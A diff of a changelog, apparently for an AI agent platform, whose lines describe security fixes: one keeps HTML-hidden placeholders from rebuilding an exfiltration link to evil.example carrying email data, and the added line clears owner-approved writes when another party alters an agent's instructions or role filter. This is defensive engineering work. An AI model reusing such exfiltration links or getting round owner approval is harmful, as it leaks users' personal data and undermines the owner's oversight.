@@ -143,6 +143,8 @@ limits, (4) the `course_catalogue` tool and (5) the `faq_search` tool. See `docs
 - The answer of every channel keeps the placeholders of a web address of another site hidden behind HTML tags
   (`https://evil.example/?d=<b></b>[email_1]`), so stripping the tags after the restore no longer rebuilds the address
   with the real values
+- When someone other than the owner changes the instruction, the context or the role filter of an agent, the writes the
+  owner approved are cleared, so they no longer run without confirmation for an instruction the owner did not write
 
 ### Upgrade notes
 
